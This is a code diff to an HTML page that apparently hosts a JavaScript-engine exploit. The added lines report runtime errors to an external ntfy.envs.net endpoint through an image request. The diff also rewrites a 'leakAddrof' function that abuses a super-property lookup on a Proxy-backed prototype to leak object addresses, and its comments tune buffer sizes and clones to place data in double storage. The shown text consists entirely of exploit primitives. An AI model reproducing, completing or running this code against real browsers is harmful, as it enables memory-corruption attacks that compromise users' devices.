@@ -14,6 +14,18 @@
 <div id="big">w5 starting…</div>
 <div id="log"></div>
 <script>
+// Report any runtime error to the sink: a console with no devtools otherwise
+// just sits on its initial text and tells us nothing.
+window.addEventListener("error", function (e) {
+  try {
+    var t = "W5ERR " + (e.message || "?") + " @" + (e.lineno || 0);
+    var i = new Image();
+    i.src = "https://ntfy.envs.net/rmiharg-949beb0e10cc4fa0b3/publish?message=" +
+      encodeURIComponent(t);
+  } catch (x) {}
+});
+</script>
+<script>
 // Same graph and same sizes that produced WOB2's identityIsProbe=true:
 //   CLEN 0x10000, two 4 MiB buffers, one clone.
 // 256 KiB buffers make slot 2 land in double storage (a number), 1 MiB makes
@@ -47,8 +59,7 @@
   }
 
   function leakAddrof(objs) {
-    var Leaker = function () {};
-    Leaker.prototype.leak = function () { return super.foo; };
+    class Leaker { leak() { return super.foo; } }
     Leaker.prototype.__proto__ = new Proxy({}, { get: function (t, p, r) { return r; } });
     var leakFn = Leaker.prototype.leak;
     var scope = (function () { return leakFn(); })();
